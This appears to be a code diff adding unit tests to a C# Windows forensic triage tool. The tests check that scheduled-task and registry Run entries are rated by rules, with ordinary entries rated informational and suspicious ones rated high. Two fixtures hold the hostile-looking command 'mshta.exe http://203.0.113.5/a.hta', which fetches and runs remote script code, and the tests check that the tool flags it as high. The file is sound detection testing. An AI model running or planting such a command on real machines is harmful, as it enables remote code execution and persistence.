@@ -163,6 +163,72 @@ namespace LogAnalyzer.UI.Tests
             Assert.Same(other, Assert.Single(CaseOverlap.NotInAFinding([told, other], [finding])));
         }
 
+        // ---------------------------------------------------------------- imported tables and registry files
+
+        private static async System.Threading.Tasks.Task<List<ParsedEvent>> Table(string name, params string[] rows)
+        {
+            var dir = System.IO.Directory.CreateTempSubdirectory("x2triage").FullName;
+            try
+            {
+                var file = System.IO.Path.Combine(dir, name);
+                await System.IO.File.WriteAllLinesAsync(file, rows.Prepend("\"header\""));
+                var list = new List<ParsedEvent>();
+                await foreach (var e in new LogAnalyzer.Infrastructure.Parsers.TriageCsvParser().ParseArtifactAsync(file, default)) list.Add(e);
+                return list;
+            }
+            finally { System.IO.Directory.Delete(dir, true); }
+        }
+
+        [Fact]
+        public async System.Threading.Tasks.Task A_table_row_gets_its_level_from_the_rules_and_not_from_words()
+        {
+            var tasks = await Table("Audit_PC_ScheduledTasks.csv", @"OneDrive Update,\,Ready,%localappdata%\Microsoft\OneDrive\OneDriveStandaloneUpdater.exe,ana",
+                @"Teams,\,Ready,C:\Users\user\AppData\Local\Microsoft\Teams\Update.exe --processStart Teams.exe,ana", @"Raport,\,Ready,powershell.exe -File C:\Scripts\raport.ps1,ana",
+                @"rau,\,Ready,mshta.exe http://203.0.113.5/a.hta,ana");
+            Assert.Equal(["Information", "Information", "Information", "High"], tasks.Select(e => e.Level));
+            var history = await Table("Audit_PC_PowerShellHistory.csv", "ana,Invoke-Command -ComputerName SRV01 { Get-Date }", "ana,whoami", "ana,Get-ChildItem .\\downloads");
+            Assert.All(history, e => Assert.Equal("Information", e.Level));
+            var drivers = await Table("Audit_PC_KernelDrivers.csv", @"disk,Disk,Running,C:\Windows\System32\drivers\disk.sys");
+            Assert.Equal("Information", Assert.Single(drivers).Level);
+            Assert.DoesNotContain("IsSigned", drivers[0].XmlData);
+            Assert.Contains("nu este scris în fișier", drivers[0].Message);
+        }
+
+        [Fact]
+        public async System.Threading.Tasks.Task A_local_user_is_not_an_administrator()
+        {
+            var user = Assert.Single(await Table("Audit_PC_LocalUsers.csv", "ion,True,2026-11-01"));
+            Assert.DoesNotContain("Administrator Local", user.Message);
+            Assert.Contains("Rol de administrator: nu este scris în fișier", user.Message);
+            Assert.Equal("Information", user.Level);
+            var admin = Assert.Single(await Table("Audit_PC_LocalAdmins.csv", @"LAB-PC\ana,S-1-5-21-1-2-3-1104,Local"));
+            Assert.Contains("grupului administratorilor", admin.Message);
+            var status = Assert.Single(await Table("Audit_PC_DefenderStatus.csv", "True,True,True"));
+            Assert.DoesNotContain("Excludere", status.Message);
+        }
+
+        [Fact]
+        public void A_run_value_from_AppData_is_ordinary_and_a_download_command_is_not()
+        {
+            var file = System.IO.Path.GetTempFileName();
+            try
+            {
+                System.IO.File.WriteAllLines(file,
+                [
+                    "Windows Registry Editor Version 5.00", @"[HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run]",
+                    @"""OneDrive""=""\""C:\\Users\\user\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\"" /background""",
+                    @"""Spotify""=""C:\\Users\\user\\AppData\\Roaming\\Spotify\\Spotify.exe""",
+                    @"""x""=""mshta.exe http://203.0.113.5/a.hta""",
+                    @"[HKEY_CURRENT_USER\Software\Temp]", @"""AppData""=""C:\\Temp""",
+                ]);
+#pragma warning disable CA1416
+                var rows = new LogAnalyzer.Infrastructure.Parsers.OfflineRegistryParser().ParseRegFile(file).ToList();
+#pragma warning restore CA1416
+                Assert.Equal(["Info", "Info", "High", "Info"], rows.Select(r => r.SuspicionLevel));
+            }
+            finally { System.IO.File.Delete(file); }
+        }
+
         /// <summary>The same event on a German Windows: only the XML field names stay.</summary>
         private static ParsedEvent Translated(ParsedEvent e)
         {
